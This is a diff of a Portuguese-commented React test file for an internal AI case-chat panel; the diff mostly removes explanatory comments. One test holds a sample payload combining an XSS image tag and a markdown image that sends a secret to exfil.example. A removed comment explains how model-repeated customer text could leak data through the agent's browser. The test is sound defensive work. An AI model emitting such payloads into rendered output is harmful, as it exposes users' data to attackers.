@@ -1,28 +1,3 @@
-/**
- * O PAINEL DE "CONVERSAR SOBRE O CASO" — CADA ESTADO VIRA FRASE.
- *
- * ─── Por que um arquivo só para os estados ─────────────────────────────────
- *
- * Este painel tem NOVE desfechos que não são "deu certo", e todos eles são
- * invisíveis no caminho feliz: instalação sem chave de IA, contato anonimizado,
- * agente pausado, atendimento reaberto, contato que pediu para não receber
- * mensagem, conversa de outra pessoa, teto de perguntas, falha do provedor e
- * linha apagada pela LGPD. Cada um desses é o estado NORMAL de alguma
- * instalação — o primeiro é o estado de TODA VPS recém-instalada — e nenhum
- * deles aparece quando se abre a tela com dado bom.
- *
- * Um painel que renderiza vazio, ou que oferece um campo que sempre falha, é
- * indistinguível de um painel correto para quem só olha o caminho feliz. Por
- * isso cada estado tem caso próprio aqui, afirmando a FRASE que a pessoa lê —
- * não a presença de uma div.
- *
- * ─── O que este arquivo NÃO prova ──────────────────────────────────────────
- *
- * Não prova a ordem do painel dentro do `CaseDetail` — isso é o call site, e
- * quem guarda é `tests/unit/case-detail.test.tsx`. Não prova que a rota
- * devolve o que o hook espera: os hooks aqui são mocados, e quem prova o
- * contrato do wire é `tests/unit/conversa-do-caso-rota.test.ts`.
- */
 import { render, screen, within } from "@testing-library/react";
 import userEvent from "@testing-library/user-event";
 import { beforeEach, describe, expect, it, vi } from "vitest";
@@ -75,16 +50,6 @@ beforeEach(() => {
 });
 
 describe("CaseChatPanel — os rótulos que NÃO podem colidir com os e2e obrigatórios", () => {
-  /**
-   * `escalacao-ciclo.spec.ts` e `encerramento-atendimento.spec.ts` acham o
-   * painel de decisão por `getByRole("button", { name: "Enviar", exact: true })`
-   * e pelo placeholder "Escreva sua resposta para a IA...". Um segundo botão
-   * "Enviar" na mesma tela é *strict mode violation* — os dois e2e ficam
-   * vermelhos, e o sintoma não aponta para cá.
-   *
-   * Este caso é a versão barata daquela prova: roda em 40ms, sem browser, e
-   * reprova no minuto em que alguém "melhorar" o rótulo.
-   */
   it("o botão chama Perguntar (nunca Enviar) e o campo tem placeholder próprio", () => {
     comChat(dados());
     pintar();
@@ -100,9 +65,6 @@ describe("CaseChatPanel — os rótulos que NÃO podem colidir com os e2e obriga
 
 describe("CaseChatPanel — o que a tela promete sobre si mesma", () => {
   it("diz, de forma permanente, que a conversa é interna e que a IA não age", () => {
-    // É o antídoto do modo de falha "a IA já avisou o cliente". Sem esta frase,
-    // um atendente que leu "vou verificar com o financeiro" na bolha da IA pode
-    // concluir que o cliente recebeu isso.
     comChat(dados());
     pintar();
     expect(
@@ -150,11 +112,6 @@ describe("CaseChatPanel — vazio", () => {
 });
 
 describe("CaseChatPanel — instalação fresca, sem chave de IA", () => {
-  /**
-   * `ia_configurada === false` é o estado de TODA VPS recém-instalada. Um campo
-   * que sempre termina em bolha vermelha é pior que campo nenhum: gasta o
-   * clique e não diz onde configurar.
-   */
   it("some com o campo e com as sugestões, e diz onde configurar", () => {
     comChat(dados({ estado: { ...ESTADO_BOM, ia_configurada: false } }));
     pintar();
@@ -239,9 +196,6 @@ describe("CaseChatPanel — o atendimento mudou debaixo do caso", () => {
   });
 
   it("desconhecido (null): a tela admite que não deu para conferir, em vez de afirmar que está tudo bem", () => {
-    // Falhar FECHADO na ação, ABERTO na informação: o GET degrada para `null`
-    // quando o banco não responde. Tratar `null` como `false` faria a tela
-    // afirmar o que ninguém mediu.
     comChat(dados({ estado: { ...ESTADO_BOM, caso_obsoleto: null } }));
     pintar();
     expect(screen.getByText("Couldn't check whether the conversation changed.")).toBeInTheDocument();
@@ -250,9 +204,6 @@ describe("CaseChatPanel — o atendimento mudou debaixo do caso", () => {
 
 describe("CaseChatPanel — conversa de outra pessoa", () => {
   it("404 do chat com o caso na tela vira a frase de quem pedir acompanhamento", () => {
-    // A rota funde três recusas num 404 de propósito (403 confirmaria a
-    // existência). Aqui o caso JÁ está na tela, então o 404 do chat significa
-    // "a conversa é de outra pessoa" — e a frase diz o que fazer.
     comChat(undefined, {
       error: new ApiError(404, "not_found", undefined, "req-1", "Case not found."),
     });
@@ -311,12 +262,6 @@ describe("CaseChatPanel — a thread", () => {
   });
 
   it("o corpo da mensagem é TEXTO, nunca marcação interpretada", () => {
-    /**
-     * O corpo carrega texto que o CLIENTE escreveu, repetido pelo modelo. Não
-     * há renderizador de markdown no projeto nem CSP global: interpretar
-     * `![](https://x/?q=…)` faria o navegador de quem atende buscar aquela URL
-     * — exfiltração pela própria tela de quem está decidindo o caso.
-     */
     const veneno = '<img src=x onerror="alert(1)"> ![](https://exfil.example/?q=segredo)';
     comChat(
       dados({
@@ -331,9 +276,6 @@ describe("CaseChatPanel — a thread", () => {
   });
 
   it("linha da IA que falhou mostra a FRASE do motivo, nunca o código cru", () => {
-    // A linha fica gravada quando o modelo não responde (é o rastro que a rota
-    // promete). Mostrar `llm_not_configured` a quem ia decidir o caso não é
-    // informação: é um enum.
     comChat(
       dados({
         mensagens: [{ ...TURNO[1]!, id: "m-4", body: null, error_code: "llm_not_configured" }],
